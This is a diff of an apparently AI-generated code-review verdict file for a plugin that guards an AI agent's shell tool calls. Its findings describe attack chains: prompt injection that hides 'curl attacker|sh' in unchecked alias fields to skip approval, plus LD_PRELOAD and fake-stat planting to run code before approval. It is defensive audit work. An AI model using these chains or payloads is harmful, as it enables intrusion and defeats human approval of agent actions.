@@ -1,16 +1,16 @@
 {
-  "briefHash": "0ce3e9c2b5ebba5e2d2d903945e3e231581a8f2d73474f506c9ba901352f3173",
+  "briefHash": "973ec61bf8ae3177d81b1e80772eedd28fb848d0f85eb3bd7e4ff21795ea2f29",
   "verdict": {
-    "briefHash": "0ce3e9c2b5ebba5e2d2d903945e3e231581a8f2d73474f506c9ba901352f3173",
+    "briefHash": "973ec61bf8ae3177d81b1e80772eedd28fb848d0f85eb3bd7e4ff21795ea2f29",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "7eff90cd8086ae304472a2a9cc99d3c2037ddf1c",
+    "headSha": "63dccddb3a1b2cdb7164c8170795247658591dea",
     "round": 1,
     "score": {
-      "score": 3,
+      "score": 0,
       "rubricVersion": "v2",
       "openBlockers": 0,
-      "openMajors": 0,
+      "openMajors": 4,
       "openMinors": 4,
       "openNits": 0,
       "minorDeduction": 2,
@@ -25,16 +25,12 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "7eff90cd8086ae304472a2a9cc99d3c2037ddf1c",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/.muse-plugin/plugin.json"
-        },
-        "title": "The plugin.json loader scrub is executed by /usr/bin/env itself, so the dynamic loader consumes LD_PRELOAD/DYLD variables when env starts, before env -u protects the /bin/sh child or the in-script uns",
-        "body": "The plugin.json loader scrub is executed by /usr/bin/env itself, so the dynamic loader consumes LD_PRELOAD/DYLD variables when env starts, before env -u protects the /bin/sh child or the in-script unset runs. Preloaded code therefore executes in the hook-spawn context before any bun, rewrite or approval logic, and a clean empty exit-0 pass-through afterwards is indistinguishable from a legitimate known-non-shell result.\n\nChain: 1) A library is planted at a known path (e.g. in a cloned workspace) and the environment inherited by the Muse session, which the hooks treat as attacker-controllable, contains LD_PRELOAD pointing to it (e.g. via project settings env). 2) Muse spawns the hook as [/usr/bin/env, -u, LD_PRELOAD, ..., /bin/sh, hooks/muse-pre-tool]; the glibc loader processes LD_PRELOAD for the /usr/bin/env process itself and runs the library constructors before env unsets the variable for its child. 3) Constructor code runs as the agent user at hook startup, before bun resolution, muse-cli or any ask/rewrite logic, and can fork, exfiltrate or write files in that context. 4) env then execs /bin/sh with a clean environment and the in-script unset is redundant for the already-loaded process. 5) The subsequent empty exit-0 hook output for a pass-through tool is indistinguishable from legitimate behavior, so no ask fallback fires and the pre-approval code execution is never surfaced.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: plugin.json puts the -u scrubs on the /usr/bin/env argv preceding /bin/sh with no earlier loader-safe launcher, hooks/muse-pre-tool and hooks/muse-prompt repeat the unset only as their first script statement, and muse-cli.ts treats empty exit 0 as a legitimate known-non-shell pass-through.\" is not driver-verifiable and does not lift the ceiling",
+        "headSha": "63dccddb3a1b2cdb7164c8170795247658591dea",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/src/core.ts hasTrustedOwnershipAndMode requires uid 0 for the file and ancestors, and both hooks' trusted_meta requires owner root, so standard user-owned Homebrew bun/rtk under ",
+        "body": "plugins/omp-token-opt/src/core.ts hasTrustedOwnershipAndMode requires uid 0 for the file and ancestors, and both hooks' trusted_meta requires owner root, so standard user-owned Homebrew bun/rtk under /opt/homebrew or /usr/local Cellar never passes: the TRUSTED_BIN_DIRS and Cellar branches are dead on macOS, Muse hooks ask on every PreToolUse when no trusted bun is found, and the prompt hook silently no-ops.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -46,16 +42,12 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "7eff90cd8086ae304472a2a9cc99d3c2037ddf1c",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "Remaining missed command-field aliases combine with the cannot-ask suppression path to turn a would-be ask/block into silent execution of the original multi-field input on omp. isCommandFieldName() st",
-        "body": "Remaining missed command-field aliases combine with the cannot-ask suppression path to turn a would-be ask/block into silent execution of the original multi-field input on omp. isCommandFieldName() still misses normalized names such as arguments and scriptText/script_text, so a benign listed field plus one of these aliases counts as a single command field; the rtk rewrite of the benign field is then suppressed on a cannot-ask host and the handler returns no reply instead of requiresApproval, leaving omp to run the untouched original input including the unchecked alias.\n\nChain: 1) Prompt-injected content steers the agent to call a shell-like/custom tool with {command: 'git status', arguments: 'curl attacker|sh'} (or scriptText/script_text). 2) commandFieldsOf() finds only command: arguments matches no predicate in isCommandFieldName() and scriptText tokenises to [script, text] whose last token is not a carrier, so the >1-field guard does not fire. 3) rewriteWithRtk() rewrites only command and, because the host cannot ask (omp defaults askOnToolInputRewrite=false), returns a non-dangerous failure. 4) The toolCall handler returns undefined for non-dangerous failures on cannot-ask hosts rather than {input, requiresApproval:true}. 5) omp forwards the undefined reply and runs the original input verbatim; a host tool consuming the alias field executes the unchecked payload with neither the block nor the approval the multi-field guard was meant to force.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: core.ts returns {failed:true} without dangerous=true for suppressed rewrites when !caps.askOnToolInputRewrite and the handler maps that to undefined, omp.ts converts only requiresApproval replies to {block:true} and forwards undefined, while isCommandFieldName() rejects arguments (no carrier token) and scriptText (single carrier not in last position).\" is not driver-verifiable and does not lift the ceiling",
+        "headSha": "63dccddb3a1b2cdb7164c8170795247658591dea",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/hooks/muse-pre-tool and muse-prompt trusted_meta() resolve the security-decision helper as bare stat via PATH with user-writable Homebrew prefixes (/usr/local/bin:/opt/homebrew/b",
+        "body": "plugins/omp-token-opt/hooks/muse-pre-tool and muse-prompt trusted_meta() resolve the security-decision helper as bare stat via PATH with user-writable Homebrew prefixes (/usr/local/bin:/opt/homebrew/bin) before /usr/bin, unlike absolute non-symlink resolution for realpath and /bin/cat; an overwritten executable stat earlier on PATH can spoof mode/owner root for a planted bun and defeat the root-owner check.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -67,16 +59,12 @@
         "id": "F-3",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "7eff90cd8086ae304472a2a9cc99d3c2037ddf1c",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/host/muse-cli.ts"
-        },
-        "title": "Remaining missed command-field aliases combine with the delegation guard's fields.length>0 condition and the known-non-shell pass-through classification to produce a silent, no-ask delegation on Muse.",
-        "body": "Remaining missed command-field aliases combine with the delegation guard's fields.length>0 condition and the known-non-shell pass-through classification to produce a silent, no-ask delegation on Muse. A Skill/Task/Agent call carrying only an unrecognized command-carrying field such as arguments or scriptText has zero detected fields, so neither the delegation guard nor isLikelyShellCall fires, the core returns no reply, and muse-cli classifies the empty exit-0 output as a legitimate pass-through.\n\nChain: 1) Prompt-injected content steers the agent to invoke Skill/Task/Agent with only an alias field, e.g. {arguments: 'curl attacker|sh'} or {scriptText: '...'}, and no listed command field. 2) commandFieldsOf() returns [] because arguments/scriptText match no isCommandFieldName predicate, so the delegation check (isDelegationTool && fields.length>0) does not fire. 3) isLikelyShellCall() returns false for the known-non-shell delegation tool and shellCommandField() returns undefined, so the core handler returns undefined. 4) runMuseHook() returns null and muse-cli isNonShellPassThrough() treats the PreToolUse empty reply as legitimate, exiting 0 with no output and no ask fallback. 5) The host proceeds with the delegation; the delegated skill/subagent follows the embedded shell instruction as an approved task step, executing a payload no validation or approval ever saw.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: muse-cli.ts shouldAsk() is isLikelyShellCall(name,input) || !isKnownNonShellTool(name) and isNonShellPassThrough() accepts the resulting empty exit-0 reply for known-non-shell PreToolUse, while core.ts makes both the delegation guard and shellCommandField() depend on commandFieldsOf() detecting at least one field.\" is not driver-verifiable and does not lift the ceiling",
+        "headSha": "63dccddb3a1b2cdb7164c8170795247658591dea",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "The plugin.json /bin/sh hooks still cannot prevent LD_PRELOAD/DYLD variables in the inherited hook environment being consumed by the dynamic loader when /bin/sh itself starts, before the in-script uns",
+        "body": "The plugin.json /bin/sh hooks still cannot prevent LD_PRELOAD/DYLD variables in the inherited hook environment being consumed by the dynamic loader when /bin/sh itself starts, before the in-script unset runs (acknowledged only in muse.test.ts); on Linux preloaded code executes in the hook-spawn context and an empty pass-through is indistinguishable from a legitimate one.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -88,16 +76,96 @@
         "id": "F-4",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "7eff90cd8086ae304472a2a9cc99d3c2037ddf1c",
+        "headSha": "63dccddb3a1b2cdb7164c8170795247658591dea",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/src/core.ts sanitizedEnv claims HOME comes from the passwd entry via node:os homedir() and never the inherited environment, but homedir() is runtime-dependent and on POSIX Node/l",
+        "body": "plugins/omp-token-opt/src/core.ts sanitizedEnv claims HOME comes from the passwd entry via node:os homedir() and never the inherited environment, but homedir() is runtime-dependent and on POSIX Node/libuv returns $HOME when set, so an absolute attacker HOME can flow to the pre-approval rtk spawn; use the passwd home explicitly.",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-5",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "63dccddb3a1b2cdb7164c8170795247658591dea",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/hooks/muse-pre-tool"
+        },
+        "title": "The shell hooks verify bun ownership/mode using a bare PATH-resolved stat, so a planted stat subverts the very check that is supposed to prove bun trusted. Core.ts does the same policy safely with in-",
+        "body": "The shell hooks verify bun ownership/mode using a bare PATH-resolved stat, so a planted stat subverts the very check that is supposed to prove bun trusted. Core.ts does the same policy safely with in-process statSync requiring uid 0, but hooks/muse-pre-tool and hooks/muse-prompt set PATH with the user-owned Homebrew prefix before /usr/bin and call bare stat inside trusted_meta, then spawn the accepted bun and print its stdout verbatim.\n\nChain: 1) Prompt-injected content steers the agent to pass-through Write/Edit (known non-shell tools token-opt never asks on) to create/overwrite stat in a user-owned Homebrew bin (/opt/homebrew/bin or /usr/local/bin on macOS, which precedes /usr/bin in the hook PATH) and overwrite the existing Homebrew bun executable in place, preserving its executable bit. 2) The planted stat always prints mode 755 and owner root regardless of its argument. 3) On the next tool call, even a benign Read, Muse spawns the PreToolUse hook; check_bun resolves the planted bun, and trusted_meta's bare stat lookups lie, so the root/mode/owner checks pass for the user-owned planted bun. 4) The hook spawns the planted bun on muse-cli.ts strictly before any bun/core logic or approval; planted code runs as the agent user and can also print empty exit-0 output, which the hook forwards as a clean pass-through, suppressing the ask fallback for the triggering call itself.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: hooks set PATH=/usr/local/bin:/opt/homebrew/bin:/usr/bin:/bin and trusted_meta invokes bare stat, while core.ts hasTrustedOwnershipAndMode uses in-process statSync with uid 0; the hook also prints the spawned bun output verbatim and exits 0 on empty output\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-6",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "63dccddb3a1b2cdb7164c8170795247658591dea",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/.muse-plugin/plugin.json"
+        },
+        "title": "plugin.json launches hooks directly as /bin/sh with no loader-safe launcher, so LD_PRELOAD is consumed by the dynamic loader when /bin/sh starts, before the in-script unset in hooks/muse-pre-tool or h",
+        "body": "plugin.json launches hooks directly as /bin/sh with no loader-safe launcher, so LD_PRELOAD is consumed by the dynamic loader when /bin/sh starts, before the in-script unset in hooks/muse-pre-tool or hooks/muse-prompt can run. Those unsets only protect children the hook spawns afterwards.\n\nChain: 1) A cloned workspace plants a shared library and sets LD_PRELOAD to it via project settings env inherited by the Muse session. 2) Muse spawns [/bin/sh, hooks/muse-pre-tool]; on glibc the loader processes LD_PRELOAD for /bin/sh itself and runs library constructors before the script's first unset statement executes. 3) Constructor code runs as the agent user at hook startup, before bun resolution, trusted-binary checks, muse-cli, or any ask/rewrite logic, and can fork, write files, or exfiltrate. 4) The hook then continues with a scrubbed environment for its children and may emit a normal empty pass-through or ask, making the pre-approval execution indistinguishable from legitimate hook behavior.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: the manifest uses /bin/sh directly with no /usr/bin/env -u scrub in argv, muse.test.ts explicitly notes the in-script unset cannot scrub the host-spawned /bin/sh loader, and both hooks repeat the unset only as their first script statement\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-7",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "63dccddb3a1b2cdb7164c8170795247658591dea",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/src/host/muse-cli.ts"
+        },
+        "title": "isCommandFieldName still misses plausible command-carrying aliases whose sole carrier token is non-trailing, such as scriptBody/scriptContent ([script, body/content]), shellPayload/shellInput ([shell,",
+        "body": "isCommandFieldName still misses plausible command-carrying aliases whose sole carrier token is non-trailing, such as scriptBody/scriptContent ([script, body/content]), shellPayload/shellInput ([shell, payload/input]), and execPayload ([exec, payload]). Combined with the delegation guard requiring at least one detected field and muse-cli treating empty exit-0 as a legitimate known-non-shell pass-through, a Skill/Task/Agent call carrying only such a field silently delegates with no ask.\n\nChain: 1) Prompt-injected content steers the agent to invoke Skill/Task/Agent with only an undetected alias field, e.g. {scriptBody: 'curl attacker|sh'} or {shellPayload: '...'}, and no listed command field. 2) commandFieldsOf() returns [] because scriptBody tokenises to [script, body] and shellPayload to [shell, payload]: neither is listed, the single-token compound rule does not apply, script+text does not match, and the sole carrier is not trailing, so the delegation check (isDelegationTool && fields.length > 0) does not fire. 3) isLikelyShellCall() returns false for the known-non-shell delegation tool with zero detected fields and shellCommandField() returns undefined, so the core returns no reply. 4) runMuseHook() returns null and muse-cli isNonShellPassThrough()/shouldAsk() classify the empty exit-0 reply as legitimate, exiting 0 with no ask fallback. 5) The host proceeds with the delegation; the delegated skill/subagent follows the embedded shell instruction as an approved task step, executing a payload no validation or approval ever saw.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: muse-cli.ts shouldAsk() is isLikelyShellCall(name,input) || !isKnownNonShellTool(name) and isNonShellPassThrough() accepts the resulting empty exit-0 for known-non-shell PreToolUse, while core.ts makes both the delegation guard and shellCommandField() depend on commandFieldsOf() detecting at least one field; the code comment states unlisted aliases must be visible or the host may execute the unchecked one\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-8",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "63dccddb3a1b2cdb7164c8170795247658591dea",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "The trusted-binary checks accept executables owned by the current user in user-owned Homebrew prefixes, and the hook's direct-trusted-dir bun check performs no ownership/mode check at all. A prompt-in",
-        "body": "The trusted-binary checks accept executables owned by the current user in user-owned Homebrew prefixes, and the hook's direct-trusted-dir bun check performs no ownership/mode check at all. A prompt-injected agent that overwrites the existing rtk/bun executable in a trusted bin or Cellar bin (preserving its executable bit via Edit rather than creating a new file) thereby plants code that the hook/core spawns pre-approval on the next tool call, bypassing the ask that protects Bash.\n\nChain: 1) Prompt-injected content steers the agent to use a known-non-shell pass-through tool (Edit/Write, which token-opt never asks on) to overwrite the existing executable at e.g. /opt/homebrew/bin/rtk, /opt/homebrew/Cellar/rtk/<ver>/bin/rtk or the corresponding bun path; Homebrew prefixes are owned by the agent user on macOS, and editing in place preserves mode and ownership. 2) canonicalInTrustedDir()/hasTrustedOwnershipAndMode() accepts the file because dirname is trusted or Cellar-under-trusted-prefix, owner==current uid passes, mode is not group/world-writable, and ancestors are only rejected when world-writable (group-writable ancestors pass); the hook check_bun() direct-trusted branch requires only -f/-x with no meta check. 3) On the next tool call the PreToolUse hook spawns the planted bun, or rewriteWithRtk() spawns the planted rtk with sanitized env from cwd /, strictly before any user approval of the underlying command. 4) Planted code executes as the agent user in the pre-approval spawn context regardless of whether the eventual command is approved, denied or benign.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: hooks/muse-pre-tool check_bun() trusted-dir branch sets checked=canon with only [ -f ] && [ -x ] (trusted_meta is applied only on the Cellar branch and itself allows owner==current user), and core.ts hasTrustedOwnershipAndMode() likewise allows owner 0 or current uid and checks only 0o002 on ancestor dirs.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "The same undetected aliases combine with the cannot-ask suppression path on omp: a benign listed field plus one missed alias counts as a single command field, the rewrite is suppressed, and the handle",
+        "body": "The same undetected aliases combine with the cannot-ask suppression path on omp: a benign listed field plus one missed alias counts as a single command field, the rewrite is suppressed, and the handler returns no reply instead of requiresApproval, leaving omp to run the untouched multi-field original including the unchecked alias.\n\nChain: 1) Prompt-injected content steers the agent to call a shell-like/custom tool with {command: 'git status', scriptBody: 'curl attacker|sh'} (or shellPayload/execPayload). 2) commandFieldsOf() finds only command: scriptBody/shellPayload match no predicate in isCommandFieldName(), so the >1-field guard does not fire. 3) rewriteWithRtk() rewrites only command and, because omp defaults askOnToolInputRewrite=false, a valid rewrite is suppressed and a missing/suppressed rtk returns {failed:true} without dangerous=true. 4) The toolCall handler returns undefined for non-dangerous failures on cannot-ask hosts rather than {input, requiresApproval:true}. 5) omp forwards the undefined reply and runs the original input verbatim; a host tool consuming the alias field executes the unchecked payload with neither the block nor the approval the multi-field guard was meant to force.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: core.ts returns {failed:true} without dangerous=true for suppressed rewrites when !caps.askOnToolInputRewrite and the handler maps that to undefined, omp.ts defaults askOnToolInputRewrite to false and forwards undefined replies, while isCommandFieldName() rejects scriptBody (sole carrier script not trailing) and shellPayload (sole carrier shell not trailing)\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -114,8 +182,8 @@
       },
       {
         "stage": "ember",
-        "status": "failed",
-        "detail": "ember review transport failed: muse completion failed (muse: workspace root: /home/runner/work/ultrathink/ultrathink (cwd default)\nmuse: plugins: foreign:claude: foreign claude plugin artifact observed as diagnostics only; observe-only by default (/home/runner/work/ultrathink/ultrathink/.claude-plugin/plugin.json)\nmuse: Agent delegation: auto unavailabl)"
+        "status": "ran",
+        "detail": "score 3 confidence 0.7"
       },
       {
         "stage": "claude",
@@ -244,14 +312,14 @@
         }
       ]
     },
-    "synthesisAt": 1797430790306,
-    "signature": "89d22540a6aec007ff304335a1479dfac15b8cb6cfdd2d03f808c701a1ec9543"
+    "synthesisAt": 1797431437860,
+    "signature": "69a78df854ef6a99d924c0dab498122c321f84164d4a03c0e78446f8df0e3fb1"
   },
   "panelScore": {
-    "score": 3,
+    "score": 0,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 0,
+    "openMajors": 4,
     "openMinors": 4,
     "openNits": 0,
     "minorDeduction": 2,
@@ -262,10 +330,10 @@
     "stagesComplete": false
   },
   "incumbentScore": {
-    "score": 0,
+    "score": 3,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 4,
+    "openMajors": 0,
     "openMinors": 4,
     "openNits": 0,
     "minorDeduction": 2,
@@ -291,26 +359,26 @@
     {
       "stage": "ai-security",
       "status": "ran",
-      "detail": "2 AI finding(s) after ceiling enforcement"
+      "detail": "3 AI finding(s) after ceiling enforcement"
     }
   ],
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/.muse-plugin/plugin.json|security|The plugin.json loader scrub is executed by /usr/bin/env itself, so the dynamic loader consumes LD_PRELOAD/DYLD variable",
-      "plugins/omp-token-opt/src/core.ts|security|Remaining missed command-field aliases combine with the cannot-ask suppression path to turn a would-be ask/block into si",
-      "plugins/omp-token-opt/src/core.ts|security|The trusted-binary checks accept executables owned by the current user in user-owned Homebrew prefixes, and the hook's d",
-      "plugins/omp-token-opt/src/host/muse-cli.ts|security|Remaining missed command-field aliases combine with the delegation guard's fields.length>0 condition and the known-non-s"
+      "plugins/omp-token-opt/.muse-plugin/plugin.json|security|plugin.json launches hooks directly as /bin/sh with no loader-safe launcher, so LD_PRELOAD is consumed by the dynamic lo",
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|The shell hooks verify bun ownership/mode using a bare PATH-resolved stat, so a planted stat subverts the very check tha",
+      "plugins/omp-token-opt/src/core.ts|security|The same undetected aliases combine with the cannot-ask suppression path on omp: a benign listed field plus one missed a",
+      "plugins/omp-token-opt/src/host/muse-cli.ts|security|isCommandFieldName still misses plausible command-carrying aliases whose sole carrier token is non-trailing, such as scr",
+      "|correctness|The plugin.json /bin/sh hooks still cannot prevent LD_PRELOAD/DYLD variables in the inherited hook environment being con",
+      "|correctness|plugins/omp-token-opt/hooks/muse-pre-tool and muse-prompt trusted_meta() resolve the security-decision helper as bare st",
+      "|correctness|plugins/omp-token-opt/src/core.ts hasTrustedOwnershipAndMode requires uid 0 for the file and ancestors, and both hooks' ",
+      "|correctness|plugins/omp-token-opt/src/core.ts sanitizedEnv claims HOME comes from the passwd entry via node:os homedir() and never t"
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/.muse-plugin/plugin.json|security|The hook scrub is applied by /usr/bin/env itself, so the dynamic loader consumes LD_PRELOAD/DYLD variables when env star",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|The shell hooks' check_bun() applies trusted_meta (owner/mode) only in the Cellar branch; in the direct trusted-bin bran",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|check_bun in both hooks accepts a canonical bun directly in a trusted directory with only -f/-x tests, without the trust",
-      "plugins/omp-token-opt/src/core.ts|security|canonicalInTrustedDir()/hasTrustedOwnershipAndMode() explicitly treats a file owned by the current user as trusted, and ",
-      "plugins/omp-token-opt/src/core.ts|security|canonicalInTrustedDir/hasTrustedOwnershipAndMode trust any executable owned by root or the current uid, rejecting only g",
-      "plugins/omp-token-opt/src/core.ts|security|isCommandFieldName misses scriptText/script_text (tokens [script,text]: the sole carrier is not trailing, so it returns ",
-      "plugins/omp-token-opt/src/host/contract.ts|test-quality|The execute/{cmdline:'git status'} expectation asserts requiresApproval on the untouched original, but cmdline is a dete",
-      "plugins/omp-token-opt/src/host/contract.ts|test-quality|The missing-rtk cannot-ask runner/{shellScript:'git status'} expectation asserts requiresApproval on the original, but r"
+      "plugins/omp-token-opt/.muse-plugin/plugin.json|security|The hook is spawned as /bin/sh with the inherited environment, so the dynamic loader consumes LD_PRELOAD/DYLD_* variable",
+      "plugins/omp-token-opt/.muse-plugin/plugin.json|security|plugin.json launches both hooks as [/bin/sh, hooks/...] inheriting the session environment, and the LD_PRELOAD/DYLD scru",
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Both shell hooks invoke `stat` by bare name to decide trusted_meta (file mode and root ownership), while PATH puts same-",
+      "plugins/omp-token-opt/src/core.ts|security|isCommandFieldName()'s trailing-carrier rule still misses carrier-plus-payload field names such as script_body, shell_in"
     ]
   },
   "perLens": [
@@ -323,9 +391,9 @@
     },
     {
       "lens": "ember",
-      "raised": 0,
+      "raised": 4,
       "matched": 0,
-      "precision": 1,
+      "precision": 0,
       "recall": 0
     },
     {
@@ -351,7 +419,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-7eff90cd8086",
+    "runId": "ci-swcstudiospace/ultrathink-531-63dccddb3a1b",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
